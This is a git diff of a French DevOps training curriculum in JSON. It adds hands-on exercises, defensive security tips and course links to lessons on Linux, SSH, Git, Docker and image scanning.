@@ -63,8 +63,43 @@
               "legende": "Se repérer sur un serveur",
               "code": "pwd            # où suis-je ?        → /home/alice\ncd /var/log    # chemin absolu\nls -l          # contenu détaillé\ncd ..          # remonter d'un niveau → /var\ncd             # retour au répertoire personnel"
             },
-            "a_retenir": "Un chemin qui commence par / est absolu ; sinon, il dépend du dossier courant. La configuration est dans /etc, les journaux dans /var/log."
-          }
+            "a_retenir": "Un chemin qui commence par / est absolu ; sinon, il dépend du dossier courant. La configuration est dans /etc, les journaux dans /var/log.",
+            "a_reproduire": [
+              "Affiche où tu es avec pwd, puis liste / avec ls -l et repère /etc, /var/log et /home.",
+              "Va dans /var/log avec un chemin absolu, reviens chez toi avec cd ~, puis remonte d'un cran avec cd ..",
+              "Cherche le fichier de configuration de SSH avec ls /etc/ssh et lis-en le début avec head."
+            ],
+            "securite": {
+              "texte": "Les dossiers sensibles sont /etc (configuration), /root et /home (données personnelles, clés SSH). Sur un serveur, un fichier inconnu dans /tmp ou un binaire dans /usr/local/bin que personne n'a installé est un signal d'alerte.",
+              "codex": "fhs"
+            }
+          },
+          "ressources": [
+            {
+              "type": "video",
+              "titre": "Linux : devenir sysadmin",
+              "source": "Xavki",
+              "url": "https://www.youtube.com/playlist?list=PLn6POgpklwWp1yRsq3-PyyisSIDg94ct9"
+            },
+            {
+              "type": "cours",
+              "titre": "Se repérer dans les fichiers",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/admin-serveurs/linux/fondamentaux/se-reperer-fichiers/"
+            },
+            {
+              "type": "lab",
+              "titre": "Bandit : un jeu pour pratiquer le terminal",
+              "source": "OverTheWire",
+              "url": "https://overthewire.org/wargames/bandit/"
+            },
+            {
+              "type": "lab",
+              "titre": "Scénarios Linux",
+              "source": "Killercoda",
+              "url": "https://killercoda.com/linux"
+            }
+          ]
         },
         {
           "id": "linux-droits",
@@ -117,8 +152,49 @@
               "legende": "Rendre un script exécutable par son propriétaire et son groupe",
               "code": "ls -l deploy.sh\n# -rw-r--r-- 1 alice devops 512 nov. 5 deploy.sh\nchmod u+x deploy.sh              # le propriétaire peut l'exécuter\nchmod 750 deploy.sh              # rwx r-x ---\nsudo chown root:devops deploy.sh"
             },
-            "a_retenir": "r=4, w=2, x=1 : on additionne pour chaque catégorie (propriétaire, groupe, autres). Donner seulement les droits nécessaires : c'est le principe du moindre privilège."
-          }
+            "a_retenir": "r=4, w=2, x=1 : on additionne pour chaque catégorie (propriétaire, groupe, autres). Donner seulement les droits nécessaires : c'est le principe du moindre privilège.",
+            "a_reproduire": [
+              "Crée un script test.sh, lis ses droits avec ls -l, puis rends-le exécutable avec chmod u+x.",
+              "Retire tout droit aux autres avec chmod o-rwx et vérifie le résultat.",
+              "Regarde ce que tu peux faire avec sudo -l, puis crée un fichier avec sudo et observe son propriétaire."
+            ],
+            "securite": {
+              "texte": "Ne réponds jamais à un « permission denied » par chmod 777 : tout le monde pourrait modifier le fichier. Une clé privée SSH doit être en 600, un fichier de secrets lisible seulement par le compte du service.",
+              "codex": "moindre-privilege"
+            }
+          },
+          "ressources": [
+            {
+              "type": "video",
+              "titre": "Linux : devenir sysadmin",
+              "source": "Xavki",
+              "url": "https://www.youtube.com/playlist?list=PLn6POgpklwWp1yRsq3-PyyisSIDg94ct9"
+            },
+            {
+              "type": "cours",
+              "titre": "Permissions Linux",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/admin-serveurs/linux/fondamentaux/utilisateurs-droits-processus/permissions-linux/"
+            },
+            {
+              "type": "cours",
+              "titre": "sudo",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/admin-serveurs/linux/fondamentaux/utilisateurs-droits-processus/sudo/"
+            },
+            {
+              "type": "lab",
+              "titre": "Bandit : un jeu pour pratiquer le terminal",
+              "source": "OverTheWire",
+              "url": "https://overthewire.org/wargames/bandit/"
+            },
+            {
+              "type": "lab",
+              "titre": "Labs Linux gratuits",
+              "source": "KodeKloud",
+              "url": "https://kodekloud.com/free-labs/linux"
+            }
+          ]
         },
         {
           "id": "linux-services",
@@ -172,8 +248,49 @@
               "legende": "Les commandes du quotidien",
               "code": "sudo systemctl status nginx    # état et dernières lignes du journal\nsudo systemctl restart nginx\nsudo systemctl enable nginx    # démarrage automatique au boot\njournalctl -u nginx -n 50      # 50 dernières lignes\njournalctl -u nginx -f         # suivre en direct"
             },
-            "a_retenir": "start = maintenant, enable = aux prochains démarrages. En cas de panne : systemctl status, puis journalctl -u <service>."
-          }
+            "a_retenir": "start = maintenant, enable = aux prochains démarrages. En cas de panne : systemctl status, puis journalctl -u <service>.",
+            "a_reproduire": [
+              "Installe nginx, puis vérifie son état avec systemctl status nginx.",
+              "Arrête-le, redémarre-le et active-le au démarrage avec systemctl enable.",
+              "Suis ses journaux en direct avec journalctl -u nginx -f pendant que tu appelles curl localhost."
+            ],
+            "securite": {
+              "texte": "Un service doit tourner sous un compte dédié, jamais root : la directive User= de l'unité le permet. systemd offre aussi des protections simples comme NoNewPrivileges=yes ou ProtectSystem=strict.",
+              "codex": "moindre-privilege"
+            }
+          },
+          "ressources": [
+            {
+              "type": "video",
+              "titre": "Linux : devenir sysadmin",
+              "source": "Xavki",
+              "url": "https://www.youtube.com/playlist?list=PLn6POgpklwWp1yRsq3-PyyisSIDg94ct9"
+            },
+            {
+              "type": "cours",
+              "titre": "Gérer les services systemd",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/admin-serveurs/linux/exploiter/systemd/services/"
+            },
+            {
+              "type": "cours",
+              "titre": "Lire les journaux avec journalctl",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/admin-serveurs/linux/fondamentaux/reseau-services-logs/journalctl/"
+            },
+            {
+              "type": "lab",
+              "titre": "Scénarios Linux",
+              "source": "Killercoda",
+              "url": "https://killercoda.com/linux"
+            },
+            {
+              "type": "lab",
+              "titre": "Terminal Ubuntu dans le navigateur",
+              "source": "Killercoda",
+              "url": "https://killercoda.com/playgrounds/scenario/ubuntu"
+            }
+          ]
         },
         {
           "id": "linux-securite",
@@ -222,9 +339,48 @@
               "legende": "Quelques commandes d'audit",
               "code": "find / -perm -4000 -type f 2>/dev/null   # binaires setuid\nsudo -l                                  # ce que je peux lancer avec sudo\ngetcap -r /usr/local/bin 2>/dev/null     # capabilities attribuées\nlsns                                     # namespaces actifs"
             },
-            "a_retenir": "Un conteneur n'est pas une machine virtuelle : c'est un processus isolé. Pas de root, pas de --privileged, et seulement les capabilities utiles."
+            "a_retenir": "Un conteneur n'est pas une machine virtuelle : c'est un processus isolé. Pas de root, pas de --privileged, et seulement les capabilities utiles.",
+            "a_reproduire": [
+              "Liste les fichiers setuid du système avec find / -perm -4000 2>/dev/null et repère passwd.",
+              "Regarde les namespaces de ton shell avec ls -l /proc/$$/ns.",
+              "Lance un conteneur avec --cap-drop ALL et vérifie qu'il ne peut plus changer le propriétaire d'un fichier."
+            ],
+            "securite": {
+              "texte": "Ces mécanismes sont la base de l'isolation des conteneurs. Un conteneur « privileged » ou lancé avec toutes les capabilities peut souvent prendre la main sur l'hôte : c'est la première chose qu'un audit vérifie.",
+              "codex": "capabilities"
+            }
           },
           "ressources": [
+            {
+              "type": "cours",
+              "titre": "Capabilities",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/admin-serveurs/linux/internals/capabilities/"
+            },
+            {
+              "type": "cours",
+              "titre": "Namespaces",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/admin-serveurs/linux/internals/namespaces/"
+            },
+            {
+              "type": "cours",
+              "titre": "cgroups",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/admin-serveurs/linux/internals/cgroups/"
+            },
+            {
+              "type": "lab",
+              "titre": "Terminal Ubuntu dans le navigateur",
+              "source": "Killercoda",
+              "url": "https://killercoda.com/playgrounds/scenario/ubuntu"
+            },
+            {
+              "type": "lab",
+              "titre": "Labs réseau et conteneurs",
+              "source": "iximiuz Labs",
+              "url": "https://labs.iximiuz.com/"
+            },
             {
               "type": "cours",
               "titre": "Sécuriser son infrastructure",
@@ -248,12 +404,6 @@
               "titre": "cgroups(7)",
               "source": "man7.org",
               "url": "https://man7.org/linux/man-pages/man7/cgroups.7.html"
-            },
-            {
-              "type": "lab",
-              "titre": "Bac à sable Ubuntu",
-              "source": "Killercoda",
-              "url": "https://killercoda.com/playgrounds/scenario/ubuntu"
             }
           ]
         }
@@ -331,8 +481,49 @@
               "legende": "Compter les erreurs d'un journal",
               "code": "grep -i error /var/log/app.log | wc -l          # nombre de lignes en erreur\ngrep -i error /var/log/app.log > erreurs.txt    # les garder dans un fichier\nfind /var/log -name '*.log' -size +100M         # gros journaux\n./deploy.sh > deploy.log 2>&1                   # sortie et erreurs dans le même fichier"
             },
-            "a_retenir": "Le pipe relie des commandes, les redirections relient une commande à un fichier. 2>&1 se place après la redirection de la sortie."
-          }
+            "a_retenir": "Le pipe relie des commandes, les redirections relient une commande à un fichier. 2>&1 se place après la redirection de la sortie.",
+            "a_reproduire": [
+              "Compte les lignes contenant « error » dans un journal avec grep -ci error.",
+              "Envoie la sortie de ls -l /etc dans un fichier, puis ajoute une ligne avec >>.",
+              "Trouve les fichiers de plus de 10 Mo sous /var avec find /var -size +10M 2>/dev/null."
+            ],
+            "securite": {
+              "texte": "Les journaux sont la première source pour repérer une attaque : grep 'Failed password' /var/log/auth.log montre les tentatives de connexion SSH ratées. Attention à ne jamais rediriger un secret vers un fichier lisible par tous.",
+              "codex": "grep"
+            }
+          },
+          "ressources": [
+            {
+              "type": "video",
+              "titre": "Linux : devenir sysadmin",
+              "source": "Xavki",
+              "url": "https://www.youtube.com/playlist?list=PLn6POgpklwWp1yRsq3-PyyisSIDg94ct9"
+            },
+            {
+              "type": "cours",
+              "titre": "Manipuler fichiers et texte",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/admin-serveurs/linux/fondamentaux/manipuler-fichiers-texte/"
+            },
+            {
+              "type": "cours",
+              "titre": "grep",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/admin-serveurs/linux/references/grep/"
+            },
+            {
+              "type": "lab",
+              "titre": "Bandit : un jeu pour pratiquer le terminal",
+              "source": "OverTheWire",
+              "url": "https://overthewire.org/wargames/bandit/"
+            },
+            {
+              "type": "lab",
+              "titre": "Scénarios Linux",
+              "source": "Killercoda",
+              "url": "https://killercoda.com/linux"
+            }
+          ]
         },
         {
           "id": "lp-admin",
@@ -378,8 +569,49 @@
               "legende": "Préparer un compte pour une application",
               "code": "sudo useradd -m -s /bin/bash alice\nsudo usermod -aG docker alice     # -a : ajouter sans retirer des autres groupes\nid alice                          # vérifier UID, GID et groupes\nsudo apt update && sudo apt install -y nginx"
             },
-            "a_retenir": "apt update met à jour la liste, apt upgrade met à jour les logiciels. Avec usermod -G, oublier -a retire l'utilisateur de ses autres groupes."
-          }
+            "a_retenir": "apt update met à jour la liste, apt upgrade met à jour les logiciels. Avec usermod -G, oublier -a retire l'utilisateur de ses autres groupes.",
+            "a_reproduire": [
+              "Crée un utilisateur avec sudo useradd -m alice, puis vérifie sa ligne dans /etc/passwd.",
+              "Crée un compte de service sans shell avec useradd --system --shell /usr/sbin/nologin app.",
+              "Mets à jour la liste des paquets avec apt update et regarde ce qui peut être mis à jour avec apt list --upgradable."
+            ],
+            "securite": {
+              "texte": "Les mises à jour de sécurité sont la protection la moins chère : unattended-upgrades les applique automatiquement. Un compte de service ne doit pas pouvoir se connecter, et chaque personne a son propre compte, jamais un compte partagé.",
+              "codex": "utilisateur-groupe"
+            }
+          },
+          "ressources": [
+            {
+              "type": "video",
+              "titre": "Linux : devenir sysadmin",
+              "source": "Xavki",
+              "url": "https://www.youtube.com/playlist?list=PLn6POgpklwWp1yRsq3-PyyisSIDg94ct9"
+            },
+            {
+              "type": "cours",
+              "titre": "Utilisateurs et groupes",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/admin-serveurs/linux/fondamentaux/utilisateurs-droits-processus/utilisateurs-groupes/"
+            },
+            {
+              "type": "cours",
+              "titre": "Gérer les paquets",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/admin-serveurs/linux/maintenir/paquets/"
+            },
+            {
+              "type": "lab",
+              "titre": "Scénarios Linux",
+              "source": "Killercoda",
+              "url": "https://killercoda.com/linux"
+            },
+            {
+              "type": "lab",
+              "titre": "Labs Linux gratuits",
+              "source": "KodeKloud",
+              "url": "https://kodekloud.com/free-labs/linux"
+            }
+          ]
         },
         {
           "id": "lp-ssh",
@@ -426,8 +658,49 @@
               "legende": "Passer d'un mot de passe à une clé",
               "code": "ssh-keygen -t ed25519 -C \"alice@poste\"   # crée ~/.ssh/id_ed25519 et id_ed25519.pub\nssh-copy-id alice@10.0.0.12              # installe la clé publique sur le serveur\nssh alice@10.0.0.12                      # connexion sans mot de passe\nscp rapport.txt alice@10.0.0.12:/tmp/"
             },
-            "a_retenir": "La clé privée reste sur ton ordinateur, la clé publique va sur les serveurs. Une clé privée ne se partage jamais, ni par chat ni dans Git."
-          }
+            "a_retenir": "La clé privée reste sur ton ordinateur, la clé publique va sur les serveurs. Une clé privée ne se partage jamais, ni par chat ni dans Git.",
+            "a_reproduire": [
+              "Génère une clé avec ssh-keygen -t ed25519 et protège-la par une phrase de passe.",
+              "Copie la clé publique sur le serveur avec ssh-copy-id, puis connecte-toi sans mot de passe.",
+              "Copie un fichier avec scp, puis lis les connexions récentes dans le journal de sshd."
+            ],
+            "securite": {
+              "texte": "Sur un serveur exposé, désactive la connexion par mot de passe (PasswordAuthentication no) et la connexion directe de root (PermitRootLogin no). Une clé privée ne quitte jamais ton poste et ne se commit jamais.",
+              "codex": "cle-ssh"
+            }
+          },
+          "ressources": [
+            {
+              "type": "video",
+              "titre": "SSH : débutant à avancé",
+              "source": "Xavki",
+              "url": "https://www.youtube.com/playlist?list=PLn6POgpklwWp0emQkznjREGn0SEkQYA6p"
+            },
+            {
+              "type": "cours",
+              "titre": "Créer et utiliser une clé SSH",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/admin-serveurs/linux/exploiter/ssh/cle-ssh/"
+            },
+            {
+              "type": "cours",
+              "titre": "Configurer le serveur sshd",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/admin-serveurs/linux/exploiter/ssh/serveur-sshd/"
+            },
+            {
+              "type": "lab",
+              "titre": "Bandit : un jeu pour pratiquer le terminal",
+              "source": "OverTheWire",
+              "url": "https://overthewire.org/wargames/bandit/"
+            },
+            {
+              "type": "lab",
+              "titre": "Terminal Ubuntu dans le navigateur",
+              "source": "Killercoda",
+              "url": "https://killercoda.com/playgrounds/scenario/ubuntu"
+            }
+          ]
         }
       ]
     },
@@ -501,8 +774,43 @@
               "legende": "Enregistrer une modification",
               "code": "git status                      # qu'est-ce qui a changé ?\ngit diff                        # le détail\ngit add src/healthcheck.js      # indexer ce fichier seulement\ngit commit -m \"Corrige le timeout du healthcheck\"\ngit log --oneline -5            # les 5 derniers commits"
             },
-            "a_retenir": "git add choisit, git commit enregistre. Rien ne part sur le serveur tant que tu ne fais pas git push."
-          }
+            "a_retenir": "git add choisit, git commit enregistre. Rien ne part sur le serveur tant que tu ne fais pas git push.",
+            "a_reproduire": [
+              "Crée un dépôt avec git init, ajoute un fichier et fais ton premier commit.",
+              "Modifie le fichier et observe la différence entre git status, git diff et git diff --staged.",
+              "Crée un .env, ajoute-le au .gitignore et vérifie que git status ne le propose plus."
+            ],
+            "securite": {
+              "texte": "Un secret commité reste dans l'historique, même après suppression du fichier : il faut le révoquer. Un .gitignore et un outil comme gitleaks en pre-commit évitent la plupart des fuites.",
+              "codex": "gitignore"
+            }
+          },
+          "ressources": [
+            {
+              "type": "video",
+              "titre": "Git pour débuter",
+              "source": "Xavki",
+              "url": "https://www.youtube.com/playlist?list=PLn6POgpklwWpUfM8BaIU1deH6peqHdmWL"
+            },
+            {
+              "type": "cours",
+              "titre": "Les bases de Git",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/developper/version/git/bases-git/"
+            },
+            {
+              "type": "cours",
+              "titre": ".gitignore",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/developper/version/git/gitignore/"
+            },
+            {
+              "type": "lab",
+              "titre": "Scénarios Git",
+              "source": "Killercoda",
+              "url": "https://killercoda.com/git"
+            }
+          ]
         },
         {
           "id": "git-branches",
@@ -550,8 +858,49 @@
               "legende": "Une branche de bout en bout",
               "code": "git switch -c feature/login     # créer la branche et s'y placer\ngit commit -am \"Ajoute le formulaire\"\ngit switch main\ngit merge feature/login         # intégrer le travail\ngit branch -d feature/login     # supprimer la branche fusionnée"
             },
-            "a_retenir": "merge préserve l'historique tel qu'il s'est passé ; rebase le réécrit pour le rendre linéaire. Règle simple : ne jamais rebaser ce qui a déjà été poussé et partagé."
-          }
+            "a_retenir": "merge préserve l'historique tel qu'il s'est passé ; rebase le réécrit pour le rendre linéaire. Règle simple : ne jamais rebaser ce qui a déjà été poussé et partagé.",
+            "a_reproduire": [
+              "Crée une branche feature, fais deux commits, puis fusionne-la dans main.",
+              "Provoque un conflit en modifiant la même ligne sur deux branches, puis résous-le.",
+              "Fais les niveaux « Introduction » de Learn Git Branching pour visualiser merge et rebase."
+            ],
+            "securite": {
+              "texte": "Ne réécris jamais (rebase, push --force) une branche partagée : tu peux effacer le travail des autres. Sur main, l'historique doit rester fiable, car il sert à savoir qui a changé quoi en cas d'incident.",
+              "codex": "branche-git"
+            }
+          },
+          "ressources": [
+            {
+              "type": "video",
+              "titre": "Git pour débuter",
+              "source": "Xavki",
+              "url": "https://www.youtube.com/playlist?list=PLn6POgpklwWpUfM8BaIU1deH6peqHdmWL"
+            },
+            {
+              "type": "cours",
+              "titre": "Les branches Git",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/developper/version/git/branches-git/"
+            },
+            {
+              "type": "cours",
+              "titre": "Merge et conflits",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/developper/version/git/merge-et-conflits/"
+            },
+            {
+              "type": "lab",
+              "titre": "Learn Git Branching (en français)",
+              "source": "learngitbranching.js.org",
+              "url": "https://learngitbranching.js.org/?locale=fr_FR"
+            },
+            {
+              "type": "lab",
+              "titre": "Scénarios Git",
+              "source": "Killercoda",
+              "url": "https://killercoda.com/git"
+            }
+          ]
         },
         {
           "id": "git-distant",
@@ -599,8 +948,49 @@
               "legende": "Proposer une modification",
               "code": "git clone git@gitlab.com:equipe/app.git\ncd app && git switch -c fix/timeout\ngit commit -am \"Augmente le timeout\"\ngit push -u origin fix/timeout   # puis ouvrir la merge request\ngit pull                         # plus tard : récupérer les nouveautés"
             },
-            "a_retenir": "fetch regarde, pull intègre. Sur une branche partagée, on ne fait jamais git push --force."
-          }
+            "a_retenir": "fetch regarde, pull intègre. Sur une branche partagée, on ne fait jamais git push --force.",
+            "a_reproduire": [
+              "Crée un projet vide sur GitLab, ajoute-le en remote origin et pousse main.",
+              "Crée une branche, pousse-la et ouvre une merge request.",
+              "Simule un collègue : clone le dépôt ailleurs, pousse un commit, puis récupère-le avec git pull."
+            ],
+            "securite": {
+              "texte": "Protège main : personne ne pousse directement, tout passe par une merge request relue et un pipeline vert. Signer ses commits et activer la double authentification sur la forge limitent l'usurpation.",
+              "codex": "merge-request"
+            }
+          },
+          "ressources": [
+            {
+              "type": "video",
+              "titre": "Git pour débuter",
+              "source": "Xavki",
+              "url": "https://www.youtube.com/playlist?list=PLn6POgpklwWpUfM8BaIU1deH6peqHdmWL"
+            },
+            {
+              "type": "cours",
+              "titre": "Les remotes",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/developper/version/git/remotes-fondamentaux/"
+            },
+            {
+              "type": "cours",
+              "titre": "Pull requests et revue de code",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/developper/version/git/pull-requests-code-review/"
+            },
+            {
+              "type": "lab",
+              "titre": "Cours GitLab pas à pas",
+              "source": "Killercoda",
+              "url": "https://killercoda.com/parker-smits/course/gitlab"
+            },
+            {
+              "type": "lab",
+              "titre": "Scénarios Git",
+              "source": "Killercoda",
+              "url": "https://killercoda.com/git"
+            }
+          ]
         }
       ]
     },
@@ -668,8 +1058,49 @@
               "legende": "Le cycle de vie d'un conteneur",
               "code": "docker run -d --name web -p 8080:80 nginx:1.27\ndocker ps                    # il tourne\ndocker logs -f web           # suivre ses journaux\ndocker exec -it web sh       # entrer dedans\ndocker stop web && docker rm web"
             },
-            "a_retenir": "L'image est le moule, le conteneur est la pièce. Supprimer un conteneur efface ce qu'il a écrit, sauf dans un volume."
-          }
+            "a_retenir": "L'image est le moule, le conteneur est la pièce. Supprimer un conteneur efface ce qu'il a écrit, sauf dans un volume.",
+            "a_reproduire": [
+              "Lance nginx avec docker run -d -p 8080:80 --name web nginx, puis ouvre-le avec curl localhost:8080.",
+              "Lis ses journaux avec docker logs, entre dedans avec docker exec -it web sh.",
+              "Arrête et supprime le conteneur, puis vérifie avec docker ps -a qu'il a disparu."
+            ],
+            "securite": {
+              "texte": "L'accès au démon Docker équivaut à être root sur la machine : n'ajoute pas n'importe qui au groupe docker. Lance tes conteneurs avec un utilisateur non root et des images de sources connues.",
+              "codex": "conteneur"
+            }
+          },
+          "ressources": [
+            {
+              "type": "video",
+              "titre": "Docker de A à Z",
+              "source": "Xavki",
+              "url": "https://www.youtube.com/playlist?list=PLn6POgpklwWq0iz59-px2z-qjDdZKEvWd"
+            },
+            {
+              "type": "video",
+              "titre": "What is Docker? (en anglais)",
+              "source": "TechWorld with Nana",
+              "url": "https://www.youtube.com/watch?v=jPdIRX6q4jA"
+            },
+            {
+              "type": "cours",
+              "titre": "Les commandes Docker",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/conteneurs/moteurs-conteneurs/docker/cli/"
+            },
+            {
+              "type": "lab",
+              "titre": "Scénarios Docker",
+              "source": "Killercoda",
+              "url": "https://killercoda.com/docker"
+            },
+            {
+              "type": "lab",
+              "titre": "Labs Docker gratuits",
+              "source": "KodeKloud",
+              "url": "https://kodekloud.com/free-labs/docker"
+            }
+          ]
         },
         {
           "id": "conteneurs-dockerfile",
@@ -716,8 +1147,49 @@
               "legende": "Un Dockerfile Node.js qui profite du cache",
               "code": "FROM node:22-alpine\nWORKDIR /app\nCOPY package*.json ./\nRUN npm ci --omit=dev\nCOPY . .\nUSER node\nCMD [\"node\", \"server.js\"]"
             },
-            "a_retenir": "Ce qui change rarement en haut, ce qui change souvent en bas : le cache fait le reste. RUN s'exécute au build, CMD au démarrage du conteneur."
-          }
+            "a_retenir": "Ce qui change rarement en haut, ce qui change souvent en bas : le cache fait le reste. RUN s'exécute au build, CMD au démarrage du conteneur.",
+            "a_reproduire": [
+              "Écris un Dockerfile pour une petite application, construis l'image et lance-la.",
+              "Modifie une ligne de code et reconstruis : observe quelles couches viennent du cache.",
+              "Ajoute USER pour ne plus tourner en root et vérifie avec docker exec … id."
+            ],
+            "securite": {
+              "texte": "Choisis une image de base minimale et à version fixe, ajoute USER pour ne pas tourner en root, et ne copie jamais de secret avec COPY : il resterait dans une couche de l'image.",
+              "codex": "dockerfile"
+            }
+          },
+          "ressources": [
+            {
+              "type": "video",
+              "titre": "Docker de A à Z",
+              "source": "Xavki",
+              "url": "https://www.youtube.com/playlist?list=PLn6POgpklwWq0iz59-px2z-qjDdZKEvWd"
+            },
+            {
+              "type": "cours",
+              "titre": "Écrire un Dockerfile",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/conteneurs/images-conteneurs/ecrire-dockerfile/"
+            },
+            {
+              "type": "cours",
+              "titre": "Bonnes pratiques Dockerfile",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/conteneurs/images-conteneurs/dockerfile-bonnes-pratiques/"
+            },
+            {
+              "type": "lab",
+              "titre": "Scénarios Docker",
+              "source": "Killercoda",
+              "url": "https://killercoda.com/docker"
+            },
+            {
+              "type": "lab",
+              "titre": "Labs Docker gratuits",
+              "source": "KodeKloud",
+              "url": "https://kodekloud.com/free-labs/docker"
+            }
+          ]
         },
         {
           "id": "conteneurs-donnees",
@@ -764,8 +1236,49 @@
               "legende": "Une application et sa base de données",
               "code": "services:\n  app:\n    build: .\n    ports: [\"8080:3000\"]\n    environment:\n      DATABASE_URL: postgres://app:secret@db:5432/app\n    depends_on: [db]\n  db:\n    image: postgres:16\n    volumes: [\"donnees:/var/lib/postgresql/data\"]\nvolumes:\n  donnees:"
             },
-            "a_retenir": "Les données vivent dans les volumes, pas dans les conteneurs. Entre services Compose, on utilise le nom du service comme nom d'hôte."
-          }
+            "a_retenir": "Les données vivent dans les volumes, pas dans les conteneurs. Entre services Compose, on utilise le nom du service comme nom d'hôte.",
+            "a_reproduire": [
+              "Lance une base PostgreSQL avec un volume nommé, supprime le conteneur, relance-le et vérifie que les données sont là.",
+              "Écris un compose.yaml avec une application et sa base, puis démarre tout avec docker compose up -d.",
+              "Depuis le conteneur de l'application, joins la base par son nom de service."
+            ],
+            "securite": {
+              "texte": "Ne publie que les ports nécessaires : une base de données n'a pas besoin de -p 5432:5432 si seule l'application la joint. Les mots de passe vont dans un fichier .env non versionné ou dans des secrets Compose.",
+              "codex": "reseau-docker"
+            }
+          },
+          "ressources": [
+            {
+              "type": "video",
+              "titre": "Docker Compose",
+              "source": "Xavki",
+              "url": "https://www.youtube.com/playlist?list=PLn6POgpklwWqaC1pdx02SrrgOaL2ZL7G0"
+            },
+            {
+              "type": "video",
+              "titre": "Ultimate Docker Compose Tutorial (en anglais)",
+              "source": "TechWorld with Nana",
+              "url": "https://www.youtube.com/watch?v=SXwC9fSwct8"
+            },
+            {
+              "type": "cours",
+              "titre": "Les volumes Docker",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/conteneurs/moteurs-conteneurs/docker/volumes/"
+            },
+            {
+              "type": "cours",
+              "titre": "Docker Compose",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/conteneurs/orchestrateurs/docker-compose/"
+            },
+            {
+              "type": "lab",
+              "titre": "Scénarios Docker",
+              "source": "Killercoda",
+              "url": "https://killercoda.com/docker"
+            }
+          ]
         }
       ]
     },
@@ -833,8 +1346,43 @@
               "legende": "Un build multi-stage pour une application Go",
               "code": "FROM golang:1.23 AS build\nWORKDIR /src\nCOPY . .\nRUN CGO_ENABLED=0 go build -o /app\n\nFROM gcr.io/distroless/static\nCOPY --from=build /app /app\nUSER nonroot\nENTRYPOINT [\"/app\"]"
             },
-            "a_retenir": "L'étiquette est pratique, le digest est exact. L'image finale ne doit contenir que ce qui sert à l'exécution."
-          }
+            "a_retenir": "L'étiquette est pratique, le digest est exact. L'image finale ne doit contenir que ce qui sert à l'exécution.",
+            "a_reproduire": [
+              "Transforme un Dockerfile en build multi-stage et compare la taille des deux images.",
+              "Étiquette ton image avec le SHA court du commit, puis pousse-la dans le registre GitLab du projet.",
+              "Récupère le digest de l'image avec docker inspect et relance-la par son digest."
+            ],
+            "securite": {
+              "texte": "Un tag peut être déplacé, un digest non : en production, épingle les images par digest. Les signatures (Cosign) et les SBOM permettent de prouver d'où vient une image et ce qu'elle contient.",
+              "codex": "registre"
+            }
+          },
+          "ressources": [
+            {
+              "type": "video",
+              "titre": "Docker de A à Z",
+              "source": "Xavki",
+              "url": "https://www.youtube.com/playlist?list=PLn6POgpklwWq0iz59-px2z-qjDdZKEvWd"
+            },
+            {
+              "type": "cours",
+              "titre": "Build multi-étapes",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/conteneurs/images-conteneurs/build-multi-etapes/"
+            },
+            {
+              "type": "cours",
+              "titre": "Identité d’une image : tag et digest",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/conteneurs/images-conteneurs/identite-d-une-image/"
+            },
+            {
+              "type": "lab",
+              "titre": "Scénarios Docker",
+              "source": "Killercoda",
+              "url": "https://killercoda.com/docker"
+            }
+          ]
         },
         {
           "id": "cc-securite",
@@ -881,8 +1429,49 @@
               "legende": "Scanner une image dans un job",
               "code": "trivy image --severity HIGH,CRITICAL --exit-code 1 registry.gitlab.com/equipe/app:1.4.0\n# --exit-code 1 : le job échoue si une faille haute ou critique est trouvée"
             },
-            "a_retenir": "On scanne à chaque build et on bloque sur les failles critiques corrigeables. Un secret dans une image est un secret publié."
-          }
+            "a_retenir": "On scanne à chaque build et on bloque sur les failles critiques corrigeables. Un secret dans une image est un secret publié.",
+            "a_reproduire": [
+              "Scanne une image ancienne avec trivy image python:3.8 et repère les failles critiques.",
+              "Compare avec une image récente et minimale, comme python:3.12-slim.",
+              "Génère le SBOM d'une image avec trivy image --format cyclonedx."
+            ],
+            "securite": {
+              "texte": "Le scan ne suffit pas : il faut une règle claire (bloquer les failles critiques corrigeables) et rescanner régulièrement les images déjà en production, car de nouvelles CVE sortent chaque jour.",
+              "codex": "scan-vulnerabilites"
+            }
+          },
+          "ressources": [
+            {
+              "type": "cours",
+              "titre": "Trivy",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/securiser/outils/trivy/"
+            },
+            {
+              "type": "cours",
+              "titre": "Sécurité Docker",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/conteneurs/moteurs-conteneurs/docker/securite/"
+            },
+            {
+              "type": "cours",
+              "titre": "SBOM",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/securiser/supply-chain/sbom/"
+            },
